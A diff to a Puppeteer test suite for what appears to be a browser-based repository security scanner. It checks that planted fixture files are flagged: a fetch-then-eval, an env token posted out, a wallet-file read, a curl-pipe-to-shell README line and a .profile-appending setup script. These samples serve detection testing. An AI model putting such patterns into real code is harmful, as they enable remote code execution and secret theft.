@@ -1,11 +1,14 @@
 import assert from "node:assert/strict";
 import { createHash } from "node:crypto";
-import { readFile } from "node:fs/promises";
+import { mkdtemp, rm, writeFile, readFile } from "node:fs/promises";
 import { gzipSync } from "node:zlib";
 import test from "node:test";
+import { tmpdir } from "node:os";
+import { join } from "node:path";
 import puppeteer from "puppeteer-core";
 
 const sha = "a".repeat(40);
+const upstream = "b".repeat(40);
 const registry = "https://registry.npmjs.org/hook-fixture/-/hook-fixture-1.0.0.tgz";
 const hostedSite = process.env.REPOPEEK_TEST_SITE;
 const origin = hostedSite ? new URL(hostedSite).origin : "http://localhost:3477";
@@ -43,13 +46,13 @@ const tarball = archive([
   } })],
 ]);
 
-test("browser verifies the locked archive and reports late install entries", async t => {
+test("browser verifies package archives, assignment evidence and coverage", async t => {
   const browser = await puppeteer.launch(process.env.CHROME_PATH
     ? { executablePath: process.env.CHROME_PATH } : { channel: "chrome" });
   t.after(() => browser.close());
-  for (const format of ["npm", "pnpm", "yarn-classic", "yarn-modern", "bad-digest", "advisory-no-lock"]) {
+  for (const format of ["homepage", "npm", "pnpm", "yarn-classic", "yarn-modern", "bad-digest", "advisory-no-lock", "partial-empty", "source-batch", "folder", "zip"]) {
     const valid = format !== "bad-digest";
-    await t.test(format, { timeout: 45_000 }, async () => {
+    await t.test(format, { timeout: 45_000 }, async scenario => {
       const page = await browser.newPage();
       // This fixture serves the English export and checks its localized report text.
       await page.evaluateOnNewDocument(() => Object.defineProperty(navigator, "languages", { get: () => ["en-US"] }));
@@ -86,8 +89,30 @@ test("browser verifies the locked archive and reports late install entries", asy
           }, null, 2);
           files["server.js"] = "module.exports = {}";
           files["src/index.js"] = 'const data = await (await fetch("/example")).text();\neval(data);';
+          files["unused/review.ts"] = 'const label: string = "demo";\nfs.readFileSync("fixture/wallet.dat");\nfetch("/example");';
+          files["web/package.json"] = JSON.stringify({dependencies:{"tailwind-animatecss-uniform":"2.0.7"}});
+          files["web/.npmrc"] = "//registry.invalid/:_authToken=DEMO_PRIVATE_VALUE";
+          files["module.wasm"] = "\x00asm\x01\x00\x00\x00";
+          files["request.py"] = 'import os, requests\ntoken = os.getenv("DEMO_TOKEN")\nrequests.post("/fixture", data=token)';
+          files[".mcp.json"] = JSON.stringify({mcpServers:{demo:{command:"echo", args:["DEMO_PRIVATE_VALUE"]}}});
+          files["unused/value.ts"] = 'export const demo = process.env.DEMO_TOKEN;';
+          files["unused/request.ts"] = 'import {demo} from "./value";\nfetch("/fixture", {body: demo});';
+          files["README.md"] = "Example only\ncurl https://fixture.invalid/example | sh";
           files["Home.py"] = 'import pickle\npickle.load(open("model.pkl", "rb"))\n';
         }
+        if (format === "partial-empty") {
+          for (const path of Object.keys(files)) delete files[path];
+          files["broken.ts"] = "const =";
+        }
+        if (format === "source-batch") {
+          for (const path of Object.keys(files)) delete files[path];
+          for (let i = 0; i < 120; i++) {
+            files[`src/demo-${i}.ts`] = `export const label: string = "demo ${i}";`;
+          }
+          files["src/a.ts"] = "export const value = process.env.DEMO_TOKEN;";
+          files["src/z.ts"] = 'import { value } from "./a"; fetch("/fixture", { body: value });';
+        }
+        let historyRequests = 0;
         let downloads = 0;
         const unexpected = [];
         let holdCommit = !hostedSite && format === "advisory-no-lock";
@@ -99,7 +124,7 @@ test("browser verifies the locked archive and reports late install entries", asy
           const headers = { "access-control-allow-origin": "*" };
           if (url.origin === origin) {
             if (hostedSite) return req.continue();
-            const path = url.pathname === "/" ? "index.html" : url.pathname.slice(1);
+            const path = url.pathname.slice(1) + (url.pathname.endsWith("/") ? "index.html" : "");
             const mime = { js: "text/javascript", css: "text/css", html: "text/html" };
             try {
               const body = await readFile(new URL("../apps/web/out/" + path, import.meta.url));
@@ -108,6 +133,30 @@ test("browser verifies the locked archive and reports late install entries", asy
           }
           if (hostedSite && url.origin === "https://static.cloudflareinsights.com" && url.pathname.startsWith("/beacon.min.js")) {
             return req.respond({ status: 204 });
+          }
+          if (format === "folder" || format === "zip") {
+            unexpected.push(req.url());
+            return req.abort();
+          }
+          if (url.origin === "https://api.github.com" && format === "advisory-no-lock") {
+            const created_at = "2025-05-01T00:00:00Z";
+            const replies = new Map([
+              ["/users/fixture", { created_at }],
+              ["/repos/fixture/repo", { created_at, fork: true, parent: { full_name: "parent/demo" } }],
+              ["/repos/parent/demo/commits", [{ sha: upstream }]],
+              [`/repos/fixture/repo/compare/${upstream}...${sha}`, {
+                base_commit: { sha: upstream }, files: [
+                  { filename: "unflagged.txt", status: "modified" },
+                  { filename: "unused/value.ts", status: "added" },
+                  { filename: "unused/request.ts", status: "added" },
+                ],
+              }],
+            ]);
+            if (url.searchParams.get("sha") === sha) replies.set("/repos/fixture/repo/commits", [{ sha, author: { id: 42 } }]);
+            if (replies.has(url.pathname)) {
+              historyRequests++;
+              return req.respond({ headers, body: JSON.stringify(replies.get(url.pathname)) });
+            }
           }
           if (url.origin === "https://api.github.com" && url.pathname === "/repos/fixture/repo/commits") {
             if (holdCommit) {
@@ -121,7 +170,7 @@ test("browser verifies the locked archive and reports late install entries", asy
             return req.respond({headers, body: JSON.stringify({sha})});
           if (url.origin === "https://api.github.com" && url.pathname === "/repos/fixture/repo/git/trees/" + sha)
             return req.respond({ headers, body: JSON.stringify({ truncated: false,
-              tree: Object.entries(files).map(([path, text]) => ({ path, type: "blob", mode: "100644", size: Buffer.byteLength(text) })),
+              tree: Object.entries(files).map(([path, text]) => ({ path, type: "blob", mode: "100644", sha: createHash("sha1").update(text).digest("hex"), size: Buffer.byteLength(text) })),
             }) });
           const prefix = `https://raw.githubusercontent.com/fixture/repo/${sha}/`;
           if (req.url().startsWith(prefix)) {
@@ -137,6 +186,59 @@ test("browser verifies the locked archive and reports late install entries", asy
           unexpected.push(req.url());
           return req.abort();
         });
+        if (format === "homepage") {
+          await page.emulateMediaFeatures([{ name: "prefers-reduced-motion", value: "no-preference" }]);
+          await page.goto(origin + "/?sample=demo#example", { waitUntil: "networkidle0" });
+          assert.deepEqual(await page.$$eval(".language-picker option", options => options.map(o => o.textContent)),
+            ["English", "繁體中文", "简体中文"]);
+          const continuous = await page.$$eval(".loupe-travel", elements => elements.map(element => {
+            const animations = element.getAnimations();
+            return animations.length > 0 && animations.every(a => a.effect.getTiming().iterations === Infinity);
+          }));
+          assert.deepEqual(continuous, [true, true]);
+          for (const [lang, width] of [["zh-TW", 390], ["zh-CN", 320], ["en", 1280]]) {
+            await page.setViewport({ width, height: 800 });
+            await Promise.all([
+              page.waitForNavigation({ waitUntil: "networkidle0" }),
+              page.select(".language-picker", lang),
+            ]);
+            const url = new URL(page.url());
+            assert.equal(url.pathname, lang === "en" ? "/" : "/" + lang + "/");
+            assert.equal(url.searchParams.get("sample"), "demo");
+            assert.equal(url.hash, "#example");
+            assert.equal(await page.$eval(".language-picker", el => el.value), lang);
+            assert.equal(await page.evaluate(() => localStorage.getItem("repopeek.locale")), lang);
+            assert.ok(await page.$eval(".site-header", el => el.scrollWidth <= el.clientWidth));
+          }
+          await page.emulateMediaFeatures([{ name: "prefers-reduced-motion", value: "reduce" }]);
+          await page.waitForFunction(() => document.querySelector(".loupe-ring").getAnimations().length === 0);
+          return;
+        }
+        if (format === "folder" || format === "zip") {
+          await page.goto(origin);
+          const dir = await mkdtemp(join(tmpdir(), "repopeek-local-"));
+          scenario.after(() => rm(dir, { recursive: true, force: true }));
+          if (format === "folder") {
+            await writeFile(join(dir, "package.json"), files["package.json"]);
+            await writeFile(join(dir, "package-lock.json"), files["package-lock.json"]);
+            await writeFile(join(dir, "setup.sh"), "echo demo >> fixture/.profile");
+            await (await page.$("input[webkitdirectory]")).uploadFile(dir);
+          } else {
+            // Deflated demo/setup.sh containing the same harmless text as the folder fixture.
+            const zip = Buffer.from("UEsDBBQAAAAIAAiVj10GQHdcHwAAAB0AAAANAAAAZGVtby9zZXR1cC5zaEtNzshXSEnNzVews1NIy6woKS1K1dcrKMpPy8xJBQBQSwECFAMUAAAACAAIlY9dBkB3XB8AAAAdAAAADQAAAAAAAAAAAAAAgAEAAAAAZGVtby9zZXR1cC5zaFBLBQYAAAAAAQABADsAAABKAAAAAAA=", "base64");
+            await writeFile(join(dir, "demo.zip"), zip);
+            await (await page.$('input[accept=".zip"]')).uploadFile(join(dir, "demo.zip"));
+          }
+          await page.waitForSelector(".report-coverage, #scan-error", {timeout: 8000});
+          assert.equal(await page.$eval(".scan-body", el => el.querySelector("#scan-error")?.textContent), undefined);
+          assert.ok(await page.$('[data-evidence*="automationPersistence"]'));
+          if (format === "folder") assert.match(await page.$eval(".file-coverage", el => el.textContent), /skipped registry downloads/);
+          assert.equal(await page.$('[data-save-scan]'), null);
+          assert.equal(await page.$$eval("[data-report-tools] > .tool-row button", els => els.length), 2);
+          assert.deepEqual(unexpected, []);
+          return;
+        }
+        const started = performance.now();
         if (format === "npm") {
           const params = new URLSearchParams({repo: "https://github.com/fixture/repo/commit/" + sha,
             scan: "1", path: ".vscode/tasks.json", rule: "taskPipe", line: "1"});
@@ -162,10 +264,64 @@ test("browser verifies the locked archive and reports late install entries", asy
         }
         await page.waitForSelector(".report-coverage");
         assert.deepEqual(unexpected, []);
-        for (const group of ["config", "launch", "dependencies", "web", "python"]) {
+        for (const group of ["config", "launch", "dependencies", "web", "source", "python", "automation"]) {
           assert.ok(await page.$(`.report-coverage [data-coverage-group="${group}"]`), group);
         }
         if (format === "advisory-no-lock") {
+          assert.equal(historyRequests, 0);
+          await page.click("[data-paths] summary");
+          assert.ok(await page.$(".path-steps li"));
+          await page.click("[data-report-tools] details:last-child summary");
+          await page.waitForSelector("[data-save-scan]", {timeout: 3000});
+          await page.click("[data-save-scan]");
+          assert.equal(await page.evaluate(() => JSON.parse(localStorage.getItem("repopeek.snapshots.v1"))[0].sha), sha);
+          const exported = await page.evaluate(async () => {
+            const click = HTMLAnchorElement.prototype.click;
+            let report;
+            HTMLAnchorElement.prototype.click = function () {
+              report = fetch(this.href).then(response => response.json());
+            };
+            try {
+              document.querySelectorAll("[data-report-tools] > .tool-row button")[1].click();
+              return await report;
+            } finally { HTMLAnchorElement.prototype.click = click; }
+          });
+          assert.equal(exported.sha, sha);
+          assert.equal(exported.priority, "high");
+          assert.ok(exported.findings.some(item => item.detail.key === "sourceFlow"));
+          assert.ok(exported.checkGroups.automation);
+          assert.ok(exported.findings.some(item => item.phase === "Project"));
+          assert.ok(exported.findings.some(item => item.path === "web/package.json" && item.advisory?.id === "MAL-2026-17667"));
+          assert.ok(exported.findings.some(item => item.path === "web/.npmrc"));
+          assert.ok(exported.findings.some(item => item.detail.values?.kind === "WebAssembly header (.wasm)"));
+          assert.ok(exported.findings.some(item => item.detail.key === "pythonSecret" && item.origin?.line === 2));
+          assert.doesNotMatch(JSON.stringify(exported), /DEMO_PRIVATE_VALUE/);
+          await page.emulateMediaType("print");
+          assert.equal(await page.$eval(".print-revision", el => getComputedStyle(el).display), "block");
+          await page.emulateMediaType("screen");
+          assert.ok(await page.$('.risk-summary[data-priority="high"]'));
+          assert.ok(await page.$('.report-coverage[data-incomplete="true"]'));
+          assert.ok(await page.$('.findings li:first-child .priority-label[data-priority="high"]'));
+          assert.ok(await page.$(`.findings a[href="https://github.com/fixture/repo/blob/${sha}/README.md#L2"]`));
+          const flowLinks = await page.$eval(
+            `.findings a[href="https://github.com/fixture/repo/blob/${sha}/unused/request.ts#L2"]`,
+            link => [...link.closest("li").querySelectorAll("a")].map(a => a.href),
+          );
+          assert.ok(flowLinks.includes(`https://github.com/fixture/repo/blob/${sha}/unused/value.ts#L1`));
+          await page.click("details[data-history] summary");
+          await page.waitForFunction(() => document.querySelector("details[data-history]")?.textContent.includes("unused/request.ts"),
+            { timeout: 5000 });
+          const changes = await page.$$eval("details[data-history] li", rows => rows.map(row => row.textContent));
+          assert.match(changes[0], /unused\/value.ts.*Scan finding/);
+          assert.match(changes[1], /unused\/request.ts.*Scan finding/);
+          assert.match(changes[2], /unflagged.txt/);
+          assert.equal(historyRequests, 5);
+          assert.deepEqual(unexpected, []);
+          const source = await page.$eval(
+            `.findings a[href="https://github.com/fixture/repo/blob/${sha}/unused/review.ts#L2"]`,
+            link => link.closest("li").textContent,
+          );
+          assert.match(source, /line 2.*line 3.*unconfirmed/);
           assert.equal(downloads, 0);
           const dependencyCoverage = await page.$eval('[data-coverage-group="dependencies"]', node => node.textContent);
           assert.match(dependencyCoverage, /lockfile/i);
@@ -176,6 +332,23 @@ test("browser verifies the locked archive and reports late install entries", asy
           const flow = await page.$eval('[data-evidence=\'["src/index.js","2","launchResponseEval"]\']', node => node.textContent);
           assert.match(flow, /src\/index\.js:1/);
           assert.ok(await page.$(`.findings a[href="https://github.com/fixture/repo/blob/${sha}/Home.py#L2"]`));
+          return;
+        }
+        if (format === "partial-empty") {
+          assert.equal(downloads, 0);
+          assert.ok(await page.$('.report-coverage[data-incomplete="true"]'));
+          assert.match(await page.$eval(".risk-summary", el => el.textContent), /cannot establish safety/);
+          assert.equal(await page.$(".findings"), null);
+          return;
+        }
+        if (format === "source-batch") {
+          scenario.diagnostic(`122 generated TS files, local browser navigation through report: ${Math.round(performance.now() - started)} ms`);
+          assert.match(await page.$eval('[data-coverage-group="source"]', el => el.textContent), /122 checked/);
+          assert.deepEqual(await page.$$eval(".findings li", rows => rows.map(row => JSON.parse(row.dataset.evidence))),
+            [["src/z.ts", "1", "sourceFlow"]]);
+          await page.click('.scan-field button[type="submit"]');
+          await page.waitForFunction(() => document.querySelector(".report-coverage")?.textContent.includes("Reused 121"), {timeout: 8000});
+          assert.ok(await page.$('[data-evidence*="sourceFlow"]'));
           return;
         }
         assert.equal(downloads, 1);
